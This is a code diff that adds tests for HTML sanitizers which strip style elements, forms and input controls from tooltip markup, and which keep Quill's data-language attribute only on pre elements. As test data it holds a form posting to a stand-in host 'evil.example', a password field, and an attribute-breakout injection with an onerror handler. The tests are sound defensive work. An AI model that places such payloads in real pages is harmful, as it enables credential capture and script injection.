@@ -17,6 +17,26 @@ describe('sanitizeTooltipHtml', () => {
         expect(out).toContain('<a>x</a>');
     });
 
+    // DOMPurify's defaults allow these, but a <style> restyles the whole page and a form control can collect or
+    // submit data, neither of which tooltip text needs.
+    it.each([
+        ['a style element', '<style>body{display:none}</style>', 'style'],
+        ['a form', '<form action="https://evil.example/collect"><b>f</b></form>', 'form'],
+        ['an input', '<input name="pw" type="password">', 'input'],
+        ['a button', '<button type="submit">Go</button>', 'button'],
+        ['a textarea', '<textarea name="t">x</textarea>', 'textarea'],
+        ['a select with options', '<select name="s"><optgroup label="g"><option>o</option></optgroup></select>', 'select, option, optgroup'],
+        ['a fieldset with a legend and label', '<fieldset><legend>l</legend><label>n</label></fieldset>', 'fieldset, legend, label'],
+        ['a datalist and an output', '<datalist id="d"><option value="v"></option></datalist><output>o</output>', 'datalist, output, option'],
+        ['an SVG style element', '<svg><style>body{display:none}</style></svg>', 'style']
+    ])('strips %s', (_name, markup, selector) => {
+        const host = document.createElement('div');
+        host.innerHTML = sanitizeTooltipHtml(`<span class="text-red-500" style="font-weight:600">x</span>${markup}`);
+        expect(host.querySelector(selector)).toBeNull();
+        expect(host.innerHTML).not.toContain('display:none');
+        expect(host.innerHTML).toContain('<span class="text-red-500" style="font-weight:600">x</span>');
+    });
+
     it('does not share the editor profile hook', () => {
         expect(sanitizeHtml('<span class="text-red-500">x</span>')).toBe('<span>x</span>');
         expect(sanitizeTooltipHtml('<span class="text-red-500">x</span>')).toBe('<span class="text-red-500">x</span>');
@@ -77,6 +97,16 @@ describe('sanitizeHtml', () => {
         expect(sanitizeHtml('<span class="ql-size-large">x</span>')).toBe('<span class="ql-size-large">x</span>');
         expect(sanitizeHtml('<p class="fixed inset-0 ql-align-right">x</p>')).toBe('<p class="ql-align-right">x</p>');
         expect(sanitizeHtml('<div class="fixed inset-0 z-50">x</div>')).toBe('<div>x</div>');
+    });
+
+    // Quill's code block names its language in data-language on <pre>; that one data attribute is kept there and
+    // nowhere else.
+    it('keeps data-language on pre only, with a plain language name', () => {
+        expect(sanitizeHtml('<pre data-language="plain">x\n</pre>')).toBe('<pre data-language="plain">x\n</pre>');
+        expect(sanitizeHtml('<pre data-language="javascript">x</pre>')).toBe('<pre data-language="javascript">x</pre>');
+        expect(sanitizeHtml('<p data-language="plain">x</p>')).toBe('<p>x</p>');
+        expect(sanitizeHtml('<pre data-language="a b" data-x="y">x</pre>')).toBe('<pre>x</pre>');
+        expect(sanitizeHtml('<pre data-language="&quot;><img src=x onerror=alert(1)>">x</pre>')).toBe('<pre>x</pre>');
     });
 
     it('drops Quill classes that are not format classes', () => {
